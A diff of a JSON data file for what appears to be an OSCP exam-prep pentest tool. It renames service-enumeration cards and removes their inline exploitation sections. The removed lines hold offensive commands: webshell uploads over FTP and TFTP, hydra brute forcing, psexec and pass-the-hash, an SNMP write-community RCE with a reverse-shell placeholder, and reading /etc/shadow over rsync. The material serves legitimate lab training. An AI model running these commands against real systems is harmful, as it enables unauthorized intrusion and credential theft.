@@ -1016,12 +1016,12 @@
  },
  {
   "id": "v6-exp-intro",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "kind": "reference",
   "env": "kali",
-  "title": "How to work a service - enumerate, then attack",
+  "title": "How to work the services - the order, and the two tabs",
   "objective": "Know the order to work the services in, and the rule that keeps you from burning exam time on the wrong one.",
-  "description": "Every card in this tab covers one service and carries both stages: what to run to find out what the service is, then what to do about it once you know. They are on the same card because that is how the service is actually worked - enumerate it, attack it, move on - rather than enumerating seventeen ports and then starting again from the top.",
+  "description": "Service Enumeration tells you what each service is. Service Exploitation is what you do about it, one card per service, in the same port order - so a service sits in the same place in both tabs. Work a service across the two rather than finishing one tab before starting the other.",
   "commands": [],
   "interpretation": "Work this tab top to bottom. The order is not reputation, it is what actually produced footholds across the nine standalone machines in the OSCP A, B and C challenge labs, cross-checked against several independent public write-ups of each.\n\nWeb gave four of the nine - but almost never as a scanned CVE. It was an exposed .git directory, a CHANGELOG naming a vulnerable dependency, a SQLite file served as a static asset, or a login panel you could only reach after another service handed you the password. Content discovery beats vulnerability scanning on these boxes.\n\nA service on a non-standard high port gave three of the nine, and it is the easiest band to walk past, because nmap labels them unknown, unisql, ftp-proxy or cgms. On all three the answer was in the fingerprint-strings block underneath the port, or in a search for the literal product name. A version number beats a port number - never discard a port because the service database has no entry for it.\n\nSNMP on UDP 161 unlocked three of the nine, and on two of those the entire TCP surface was a dead end - one of them scanned as entirely filtered. UDP is not a fallback you run when stuck; it goes in the first scan batch on every target.\n\nFTP featured in three, usually as the information source rather than the exploit: SSH keys, document metadata that gave a username list, weak credentials. Anonymous access is worth testing on every port the scan calls FTP, not only 21.\n\nSMB gave zero footholds on zero of the nine. That is not a reason to skip it - it is still where the hostname, the domain, the OS and the user list come from, and on the AD set it matters a great deal - but it is a reason not to spend an hour on it before you have looked at the bands above.\n\nDatabases gave one, and it was Aerospike rather than anything in the usual list, on a box that had 3306 and 5432 open as decoys. On the AD set the position reverses completely: MSSQL on the second member server is load-bearing in those labs.\n\nTwo rules save more time than any technique here. Never attack a service you have not enumerated: the version, the share list or the user list usually names the attack for you. And try every credential you hold against every service that accepts one before you reach for an exploit - these labs reuse passwords across services far more often than they ship an unpatched daemon.\n\nNothing is hidden. A card whose port is not open on this box sinks to the bottom of the tab rather than disappearing, so you can still open it.",
   "links": [
@@ -1046,7 +1046,7 @@
  },
  {
   "id": "v3-enum-nxcplus",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "nxc_plus — run FIRST: multi-protocol auto-enum",
   "description": "Run nxc_plus BEFORE individual service commands. One command covers SMB, SSH, LDAP, FTP, MSSQL, RDP, WinRM, VNC, NFS — null/guest sessions, shares, signing, OS detection. With creds: auto SAM/LSA dump, GPP, delegation, BloodHound, Kerberoast, and credential reuse across all hosts. It replaces a dozen individual commands.",
   "commands": [
@@ -1133,7 +1133,7 @@
  },
  {
   "id": "v3-sa-14e",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "Unknown and non-standard ports - the fingerprint-strings card (23, unknown)",
   "description": "nmap labels a service it does not recognise unknown, or worse, guesses a name from the port number and gets it wrong. Underneath that line it prints the raw bytes the service sent back - the fingerprint-strings block - and that is usually the product name in plain text.",
   "commands": [
@@ -1217,7 +1217,7 @@
  },
  {
   "id": "v3-sa-6",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "FTP enumeration (21)",
   "description": "Check for anonymous login first — it's a common finding. Download everything accessible. Check for writable directories and version for known exploits.",
   "commands": [
@@ -1317,68 +1317,18 @@
     "id": "v3-sa-25",
     "title": "Searchsploit for known CVEs",
     "why": "the backdoored FTP daemon versions"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-ftp",
     "title": "FTP exploitation - anonymous write and credential reuse (21)",
-    "objective": "Find out whether this FTP root is somewhere that executes, and whether its credentials open anything else.",
-    "description": "FTP on its own is rarely the foothold. FTP whose directory is also a webroot very often is, and that single overlap is worth checking before anything else on the service.",
-    "commands": [
-     {
-      "cmd": "ftp -n $IP <<< $'user anonymous anonymous\\nbinary\\nput shell.php\\nls\\nquit'",
-      "explanation": "Test anonymous write. If the put succeeds the next question is only whether anything serves that directory"
-     },
-     {
-      "cmd": "curl http://$IP/shell.php",
-      "explanation": "The check that matters: is the FTP root the webroot. Try the filename at every web port and vhost you found"
-     },
-     {
-      "cmd": "wget -m --no-passive ftp://anonymous:anonymous@$IP",
-      "explanation": "Mirror the whole tree when write is refused. Read is still worth having - config files and backups live here"
-     },
-     {
-      "cmd": "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt -f ftp://$IP",
-      "explanation": "Only once enumeration gave you real usernames. -f stops at the first hit"
-     }
-    ],
-    "expected": "The put prints a 226 Transfer complete, or 550 Permission denied. curl returns the file contents, your shell executing, or a 404. wget writes a directory tree under $IP. hydra prints a host login password line per valid pair.",
-    "interpretation": "The whole value of anonymous FTP write is whether another service reads the same directory. Upload a harmless marker first and go looking for it over HTTP on every port and vhost you found - if it comes back, replace it with a webshell and you have the box. If nothing serves it, write access is still worth noting but is not a foothold on its own. Read-only anonymous access is worth a full mirror every time, because the payoff is a credential in a config file, a backup archive or a script, not the files themselves. Version matters here more than on most services: vsftpd 2.3.4 and ProFTPD 1.3.3c carry backdoors that searchsploit will name outright, so check the banner you captured during enumeration before you spend time on anything else. Brute forcing FTP is a last resort and only against usernames you actually enumerated - a blind run against rockyou is an hour you will not get back on the exam. Check anonymous access on every port the scan identified as FTP, not just 21 - putting it on an unusual high port is a standard lab trick, and the whole box can turn on a service you skipped because of its port number. If a listing hangs rather than refusing, switch to passive mode before concluding anything.",
-    "alternatives": [
-     {
-      "cmd": "nmap -Pn --script ftp-anon -p '<ALL_FTP_PORTS>' $IP",
-      "explanation": "Anonymous FTP is not only on 21 - lab boxes have shipped it on high ports, so test every port the scan called ftp"
-     },
-     {
-      "cmd": "ftp -n $IP <<< $'user anonymous anonymous\\npassive\\nls\\nquit'",
-      "explanation": "Retry in passive mode. A listing that hangs in active mode is a firewall, not an empty directory"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 6
  },
  {
   "id": "v3-sa-5",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "SSH enumeration (22)",
   "description": "SSH itself is rarely exploitable on modern versions. Focus on banner grabbing for the OS version, then credential attacks if you find usernames. Check for exposed SSH keys on web directories.",
   "commands": [
@@ -1467,70 +1417,18 @@
   "ports": [
    "22"
   ],
-  "attack": [
+  "priority": 27,
+  "seeAlso": [
    {
+    "id": "v6-exp-ssh",
     "title": "SSH exploitation - key reuse, found keys and targeted spraying (22)",
-    "objective": "Get a shell over SSH using a key or password you found elsewhere, rather than by attacking the daemon.",
-    "description": "The SSH daemon itself is almost never the vulnerability. What gets you in is a private key from a readable share, a password reused from another service, or a username that takes its own name as a password.",
-    "commands": [
-     {
-      "cmd": "chmod 600 ./found_key && ssh -i ./found_key <USER>@$IP",
-      "explanation": "Any private key you recovered from a share, a web directory or a database. SSH refuses a key with loose permissions"
-     },
-     {
-      "cmd": "ssh-keygen -y -f ./found_key",
-      "explanation": "Prints the public key, which names the user the key belongs to when the comment survived"
-     },
-     {
-      "cmd": "nxc ssh $IP -u users.txt -p passwords.txt --continue-on-success",
-      "explanation": "Spray credentials you already hold across the user list. Not a wordlist run - a reuse test"
-     },
-     {
-      "cmd": "hydra -l <USER> -P /usr/share/wordlists/rockyou.txt -t 4 -f ssh://$IP",
-      "explanation": "Last resort, one real username, -t 4 because SSH throttles and a higher rate just produces false negatives"
-     }
-    ],
-    "expected": "A successful key login prints the motd and a shell prompt. A rejected key prints Permission denied (publickey). An encrypted key prompts Enter passphrase. nxc prints [+] per working pair. hydra prints a host login password line on success.",
-    "interpretation": "Spend your time finding the credential, not attacking the service. Every SSH foothold on the exam comes from somewhere else on the box: a key in a readable NFS or SMB share, a key in a backup archive, a password in a database or a config file, or a password already working on another service. An encrypted private key is not a dead end - ssh2john and then john against rockyou cracks lab passphrases quickly, and that is a far better use of an hour than brute forcing the daemon. Check the key permissions before you conclude a key does not work: SSH silently refuses anything more open than 600, and that error looks identical to a wrong key. Brute forcing SSH is the single biggest time sink on the exam. Run it only against a username you actually enumerated, keep the thread count low, and let it run in the background while you work something else rather than watching it.",
-    "alternatives": [
-     {
-      "cmd": "ssh -i ./found_key -o PubkeyAcceptedKeyTypes=+ssh-rsa -o HostKeyAlgorithms=+ssh-rsa '<USER>'@$IP",
-      "explanation": "An old RSA key against a current OpenSSH client is refused by policy, not by the server - this re-enables it"
-     },
-     {
-      "cmd": "ssh2john ./found_key > key.hash && john --wordlist=/usr/share/wordlists/rockyou.txt key.hash",
-      "explanation": "An encrypted key is not a dead end. Lab passphrases crack in minutes"
-     },
-     {
-      "cmd": "puttygen key.ppk -O private-openssh -o id_rsa",
-      "explanation": "A .ppk from a Windows box is not an OpenSSH key until you convert it"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 27
+  ]
  },
  {
   "id": "v3-sa-9",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "SMTP enumeration (25)",
   "description": "SMTP can reveal valid usernames via VRFY and EXPN commands. Useful for building a user list for password attacks.",
   "commands": [
@@ -1622,59 +1520,18 @@
     "id": "v3-sa-27b",
     "title": "Client-side attacks",
     "why": "where an open relay actually gets used"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-mail",
     "title": "Mail exploitation - relay, mailbox access and the client-side handoff (25, 110, 143)",
-    "objective": "Decide whether this mail service gives you a mailbox, a relay you can phish through, or only a user list.",
-    "description": "Mail is rarely a direct foothold. It is a user list, a credential test and, when a client-side attack is in scope, the delivery mechanism for one.",
-    "commands": [
-     {
-      "cmd": "nc -nv $IP 25",
-      "explanation": "Talk to the service by hand. VRFY, EXPN and RCPT TO are how you confirm which users exist"
-     },
-     {
-      "cmd": "swaks --to <USER>@<DOMAIN> --from admin@<DOMAIN> --server $IP --body \"<BODY>\"",
-      "explanation": "Test whether the server relays for you. A delivered message to an external address is an open relay"
-     },
-     {
-      "cmd": "curl -k --url imaps://$IP --user \"<USER>:<PASS>\" --request \"EXAMINE INBOX\"",
-      "explanation": "Cash in a credential you already hold. Mailboxes carry passwords for every other service"
-     },
-     {
-      "cmd": "nxc smtp $IP -u users.txt -p '<PASS>'",
-      "explanation": "Spray one known password across the user list rather than many passwords at one user"
-     }
-    ],
-    "expected": "The nc session prints a 220 banner and responds to each verb with a 250, 252 or 550 code. swaks prints the full SMTP conversation and whether the message was accepted. A successful curl prints the IMAP EXAMINE response with a message count; a failure prints AUTHENTICATIONFAILED.",
-    "interpretation": "Set your expectation correctly: on a standalone exam box mail is almost always a supporting service, and the thing you take from it is a confirmed list of usernames for use elsewhere. VRFY is frequently disabled, so fall back to RCPT TO, which leaks the same information through the acceptance code. An open relay only matters when the box is clearly built around a client-side attack - a user who reads mail, a document handling workflow - and in that case this card hands off to the client-side attack material rather than resolving here. A mailbox you can actually open is the real prize and is worth reading in full, because password reset mail, onboarding mail and automated notifications routinely contain credentials in cleartext. Treat POP3 and IMAP as credential checks first: if a password you already hold is accepted here, it is reused, and that is a stronger signal than anything in the mailbox.",
-    "install": "swaks is not installed by default on this box - sudo apt install swaks, or test relay by hand through nc.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 16
  },
  {
   "id": "v3-sa-10",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "DNS enumeration (53)",
   "description": "If DNS is open, attempt zone transfers. Add discovered hostnames to /etc/hosts — virtual hosting means different content on the same IP.",
   "commands": [
@@ -1757,7 +1614,7 @@
  },
  {
   "id": "v6-svc-tftp",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "TFTP enumeration (69 UDP)",
@@ -1818,64 +1675,18 @@
     "id": "v4-recon-udp",
     "title": "UDP scanning",
     "why": "the scan that has to run before this port is ever seen"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-tftp",
     "title": "TFTP exploitation - blind writes into a served directory (69 UDP)",
-    "objective": "Find out whether this TFTP server will take a file, and whether anything else on the box serves the directory it lands in.",
-    "description": "TFTP has no authentication and no directory listing, so it is worked blind: you can only confirm a write by reading the file back or by finding it through another service.",
-    "commands": [
-     {
-      "cmd": "tftp $IP -c put /etc/hostname test.txt",
-      "explanation": "Test write with something harmless. No output at all is what success looks like here"
-     },
-     {
-      "cmd": "tftp $IP -c get test.txt /tmp/tftp-readback",
-      "explanation": "Read it back. This is the only confirmation TFTP gives you that the write landed"
-     },
-     {
-      "cmd": "tftp $IP -c put shell.php shell.php",
-      "explanation": "The payload, once a write is confirmed and you know where the root is"
-     },
-     {
-      "cmd": "nmap -sU -p 69 --script tftp-enum $IP",
-      "explanation": "Guess common filenames when write is refused - router and switch configs are the usual prize"
-     }
-    ],
-    "expected": "tftp prints nothing on a successful put or get and returns to the prompt. A failure prints Error code 2: Access violation or times out. The readback file appears in /tmp. tftp-enum prints each filename it found.",
-    "interpretation": "Everything here depends on locating the TFTP root, because a write you cannot reach is not a foothold. On Windows it is often a tool-specific directory such as a SolarWinds or PXE folder, on Linux usually /srv/tftp or /var/lib/tftpboot - and the one case that pays immediately is when it overlaps a webroot, so try the filename over HTTP as soon as a put succeeds. The silence is the hardest part of the service: no listing, no confirmation, no error you can trust, so always put a harmless marker and get it back before you conclude anything. Read-only TFTP is still worth ten minutes with tftp-enum, because network device configs stored here carry hashed or even cleartext credentials that are then reused elsewhere in the set. Remember it is UDP: an open|filtered result from the scan is not a negative, and this is one of the services worth testing anyway.",
-    "alternatives": [
-     {
-      "cmd": "for f in config.txt startup-config running-config system.cfg backup.cfg; do tftp $IP -c get $f /tmp/tftp-$f; done",
-      "explanation": "The filenames worth guessing blind. Network device configs carry credentials that are reused elsewhere"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 12
  },
  {
   "id": "v6-svc-runix",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "Legacy UNIX services — finger, rexec, rlogin, rsh (79, 512-514)",
@@ -1948,58 +1759,18 @@
     "id": "v3-sa-5",
     "title": "SSH enumeration (22)",
     "why": "where the usernames you just collected are worth trying next"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-runix",
     "title": "r-services exploitation - trust relationships without a password (512-514)",
-    "objective": "Find out whether this host trusts a username or a machine enough to let you in with no password at all.",
-    "description": "rlogin, rsh and rexec authenticate on trust rather than a password. A .rhosts or hosts.equiv entry means the right username from the right host simply gets a shell.",
-    "commands": [
-     {
-      "cmd": "rlogin -l root $IP",
-      "explanation": "The direct attempt. Try root first, then every username enumeration produced"
-     },
-     {
-      "cmd": "rsh $IP -l <USER> id",
-      "explanation": "Run a single command instead of taking a session - faster for testing a list of usernames"
-     },
-     {
-      "cmd": "finger <USER>@$IP",
-      "explanation": "Confirm which accounts exist and which are logged in, before spending attempts on names that do not"
-     },
-     {
-      "cmd": "nmap -Pn --script rlogin-brute,rexec-brute -p 512,513 $IP",
-      "explanation": "Only when trust is refused and enumeration gave you real usernames"
-     }
-    ],
-    "expected": "A trusted rlogin drops straight to a shell prompt with no password. An untrusted one prints Password: or permission denied. rsh prints the command output or poll: protocol failure in circuit setup. finger prints a Login Name TTY Idle table, or nothing for an unknown user.",
-    "interpretation": "The presence of r-services on a modern lab box is a deliberate signpost rather than an accident - they are forty years obsolete, so if they are running they are almost certainly the intended route. Work them before anything slower. Trust is per username, so a refusal for root says nothing about the other accounts; run through every name enumeration gave you, and remember that a wildcard .rhosts accepts any username from any host. finger is the natural partner here because it names the accounts worth trying and shows who is currently logged in, which is the same information the trust is usually built around. Brute forcing is the fallback and a poor one - these daemons are slow and often drop connections, so a short list of real usernames with a short list of likely passwords is the only version of it worth running on the exam.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 18
  },
  {
   "id": "v3-sa-3",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "HTTP/HTTPS enumeration (80, 443, 8080, etc.)",
   "description": "Web services are the most common initial access vector on the OSCP. Check technologies, directories, virtual hosts, and page source. Always check both HTTP and HTTPS. Check EVERY port running HTTP.",
   "commands": [
@@ -2132,7 +1903,7 @@
  },
  {
   "id": "v3-sa-14h",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "WordPress deep enumeration",
   "description": "WordPress is the most common CMS on OSCP. Go deeper than basic wpscan: REST API, xmlrpc brute force, debug logs, aggressive plugin detection.",
   "commands": [
@@ -2228,7 +1999,7 @@
  },
  {
   "id": "v3-sa-13",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "Kerberos enumeration (88)",
   "description": "Kerberos on a standalone machine likely means it's domain-joined. Enumerate valid usernames via Kerberos — no credentials needed.",
   "commands": [
@@ -2326,7 +2097,7 @@
  },
  {
   "id": "v3-sa-14f",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "POP3 / IMAP email enumeration (110, 143, 993, 995)",
   "description": "Email services may contain credentials, internal info, or password reset tokens. Login and read every email.",
   "commands": [
@@ -2419,7 +2190,7 @@
  },
  {
   "id": "v6-svc-rpcbind",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "kind": "check",
   "env": "kali",
   "ports": [
@@ -2475,7 +2246,7 @@
  },
  {
   "id": "v3-sa-11",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "MSRPC enumeration and RID cycling (135)",
   "description": "Linux RPC (111) is the portmapper and points at NFS and other RPC services. On Windows, user enumeration and RID cycling run over the SMB named pipes on 445 (the SAMR and LSARPC interfaces), with 135 as the endpoint mapper - so expect these commands to depend on 445 being open.",
   "commands": [
@@ -2569,7 +2340,7 @@
  },
  {
   "id": "v3-sa-4",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "SMB enumeration (139, 445)",
   "description": "SMB is common on Windows and sometimes Linux. Check for null sessions, shares, users, and known vulnerabilities. Anonymous access to shares is a frequent win.",
   "commands": [
@@ -2713,76 +2484,18 @@
     "id": "v3-sa-26",
     "title": "Reverse shell generation & listeners",
     "why": "the payload to plant on a writable share"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-smb",
     "title": "SMB exploitation - shares, exec and EternalBlue (139, 445)",
-    "objective": "Turn SMB access into files you can read, files you can plant, or a shell - in that order of likelihood.",
-    "description": "SMB is the single most productive non-web service on OSCP. Three separate routes live here: reading what anonymous access already gives you, writing somewhere that something else executes, and running code directly with a credential.",
-    "commands": [
-     {
-      "cmd": "smbclient -N //$IP/'<SHARE>' -c 'recurse ON; prompt OFF; mget *'",
-      "explanation": "Pull an anonymous share down whole. Scripts, backups and config files on a share are where credentials come from"
-     },
-     {
-      "cmd": "nxc smb $IP -u <USER> -p <PASS> -x whoami",
-      "explanation": "Command execution with a credential. Drop -x and add --shares or --sam to see what the account reaches first"
-     },
-     {
-      "cmd": "impacket-psexec <DOMAIN>/<USER>:<PASS>@$IP",
-      "explanation": "A SYSTEM shell when the account is a local admin. Try impacket-wmiexec instead if psexec is caught or the share write fails"
-     },
-     {
-      "cmd": "nmap -Pn --script smb-vuln-ms17-010 -p 445 $IP",
-      "explanation": "Confirm EternalBlue before spending time on it. Only worth running against unpatched Windows 7 and 2008 era hosts"
-     }
-    ],
-    "expected": "The smbclient pull prints getting file lines, or NT_STATUS_ACCESS_DENIED. nxc prints Pwn3d! next to the host when the account can execute, and otherwise just [+] for a valid login. psexec prints a service upload then a shell as nt authority\\system. The nmap script prints State: VULNERABLE or nothing at all.",
-    "interpretation": "Work the three routes in order of cost. Anonymous read is free: pull every readable share down in full and grep it offline, because the win is almost always a credential in a script or an unattend file rather than a flag sitting in the open. Write access is next: a writable share is only a foothold if something reads from it, so look for a webroot, a scripts directory or a share something scheduled picks up - and remember a writable share is also where you plant an SCF or URL file to capture a hash from anyone browsing it. Execution is last because it needs a credential, and when you have one nxc tells you in a single line whether it is worth more than a login: Pwn3d! means local admin, a bare [+] means a valid password with no admin rights, which is still a finding and still feeds the rest of the set. EternalBlue is the exception to all of this - it needs nothing - but it is rare on current OSCP machines and the exploit is unstable enough that it is worth running only once the scan actually supports it. Do not burn a Metasploit use on it without checking you still have the allowance. Two mechanical traps waste more time here than any technique. smbclient mget pulls nothing unless you set mask \"\" first, so an empty download is usually your command and not an empty share. And every impacket tool wants -hashes LM:NT, so an NT hash on its own still needs the leading colon. If nxc gives a valid login but no Pwn3d! on a non-domain-joined Windows host, that can be UAC remote restrictions rather than missing rights - LocalAccountTokenFilterPolicy set to 1 is what removes it, and that is worth knowing exists rather than assuming the account is not admin.",
-    "alternatives": [
-     {
-      "cmd": "smbclient -N //$IP/'<SHARE>'",
-      "explanation": "Interactive. Then: mask \"\" then recurse ON then prompt OFF then mget * - mget silently pulls nothing if the mask is left at its default"
-     },
-     {
-      "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
-      "explanation": "Pass the hash. The leading colon is the empty LM half - omit it and it fails without saying why"
-     },
-     {
-      "cmd": "impacket-smbexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-      "explanation": "When psexec is caught or the ADMIN$ write fails. Noisier output, no file written to disk"
-     },
-     {
-      "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -M spider_plus",
-      "explanation": "Walk every readable share and index it, instead of guessing which one holds the credential"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 7
  },
  {
   "id": "v3-sa-7",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "SNMP enumeration (161 UDP)",
   "description": "SNMP with default community strings leaks enormous info: running processes, installed software, network config, sometimes credentials. Often overlooked — check your UDP scan.",
   "commands": [
@@ -2880,74 +2593,18 @@
   "ports": [
    "161"
   ],
-  "attack": [
+  "priority": 5,
+  "seeAlso": [
    {
+    "id": "v6-exp-snmp",
     "title": "SNMP exploitation - write community to command execution (161 UDP)",
-    "objective": "Determine whether the community string you found is read-only or read-write, and if read-write, turn it into command execution.",
-    "description": "A read community is an information leak. A read-write community on Linux net-snmp is remote command execution through NET-SNMP-EXTEND-MIB, which is one of the least known paths on the exam.",
-    "commands": [
-     {
-      "cmd": "snmpwalk -v2c -c <COMMUNITY> $IP NET-SNMP-EXTEND-MIB::nsExtendObjects",
-      "explanation": "List any commands the daemon is already configured to run. Sometimes the box hands you this with no write needed"
-     },
-     {
-      "cmd": "snmpset -v2c -c <COMMUNITY> $IP nsExtendStatus.\\\"x\\\" i 6",
-      "explanation": "Probe for write access with a harmless delete of a non-existent entry. noSuchName means read-only"
-     },
-     {
-      "cmd": "snmpwalk -v2c -c <COMMUNITY> $IP 1.3.6.1.4.1.77.1.2.25",
-      "explanation": "Windows user accounts over SNMP - usernames for spraying when write is not available"
-     },
-     {
-      "cmd": "snmpwalk -v2c -c <COMMUNITY> $IP 1.3.6.1.2.1.25.4.2.1.2",
-      "explanation": "Running process names, which name the software to attack and sometimes show credentials in a command line"
-     }
-    ],
-    "expected": "snmpwalk prints OID = TYPE: value lines, or Timeout: No Response when the community is wrong. A read-only snmpset prints Error in packet. Reason: noSuchName or notWritable; a writable one returns the OID you set.",
-    "interpretation": "Test for write before you plan anything around it - most SNMP you meet is read-only and the entire extend trick depends on write. When it is writable, the sequence is to create an nsExtend entry whose command is your payload, then read nsExtendOutput to run it; the daemon executes as root on most net-snmp builds, so this is a foothold and a privilege escalation in one step. Read-only is still a strong card. The Windows account OID gives you a real user list for spraying, the process table names the software worth attacking, and the running process arguments have handed out cleartext passwords on more than one lab box. Community strings are rarely exotic: public and private cover most of what you will meet, and private is the one that tends to be writable. Try v2c before v1 and treat an open|filtered UDP result as worth attempting rather than as a negative.",
-    "alternatives": [
-     {
-      "cmd": "snmpset -m +NET-SNMP-EXTEND-MIB -v 2c -c '<COMMUNITY>' $IP 'nsExtendStatus.\"cmd\"' = createAndGo 'nsExtendCommand.\"cmd\"' = /bin/bash 'nsExtendArgs.\"cmd\"' = '-c <REVSHELL>'",
-      "explanation": "The write-community RCE in one statement: register an extend entry whose command is your payload"
-     },
-     {
-      "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.4.1.8072.1.3.2",
-      "explanation": "Reading the extend tree is what executes it. Start your listener before this, not after"
-     },
-     {
-      "cmd": "onesixtyone -c /usr/share/doc/onesixtyone/dict.txt $IP",
-      "explanation": "Fastest way to find the community string before any walk. Try public, private, manager, cisco, admin"
-     },
-     {
-      "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.2.1.25.6.3.1.2",
-      "explanation": "Installed software, which names the version-specific exploit worth looking up"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 5
+  ]
  },
  {
   "id": "v3-sa-14a",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "LDAP enumeration (389, 636)",
   "description": "LDAP on standalone boxes indicates directory services or domain-joined systems. Check for anonymous bind — often leaks users, groups, and sometimes passwords in description fields.",
   "commands": [
@@ -3052,7 +2709,7 @@
  },
  {
   "id": "v6-svc-rsync",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "rsync enumeration (873)",
@@ -3122,58 +2779,18 @@
     "id": "v3-sa-8",
     "title": "NFS enumeration (2049)",
     "why": "the other unauthenticated network filesystem to check on the same host"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-rsync",
     "title": "rsync exploitation - reading and writing a module (873)",
-    "objective": "Establish whether an rsync module is readable, writable, or both - and whether writing it reaches somewhere that runs.",
-    "description": "An rsync daemon with an unauthenticated module is a file share with no interface warning you about it. Read is common, write is less common and usually decisive.",
-    "commands": [
-     {
-      "cmd": "rsync -av --list-only rsync://$IP/<MODULE>/",
-      "explanation": "List a module without pulling it. Do this first so you know the size and shape before committing"
-     },
-     {
-      "cmd": "rsync -av rsync://$IP/<MODULE>/ ./loot-rsync/",
-      "explanation": "Pull the module down for offline review"
-     },
-     {
-      "cmd": "rsync -av ./payload rsync://$IP/<MODULE>/",
-      "explanation": "Test write. A module exporting a home directory lets you place authorized_keys; one exporting a webroot takes a shell"
-     },
-     {
-      "cmd": "rsync -av -e \"ssh -p 873\" <USER>@$IP:/etc/shadow ./",
-      "explanation": "Only when the daemon is rsync over SSH rather than the bare protocol - the two look alike in a scan"
-     }
-    ],
-    "expected": "The listing prints a permission, size, date and name per entry. A pull prints each file then a sent/received byte summary. A refused write prints ERROR: module is read only. A wrong module name prints Unknown module.",
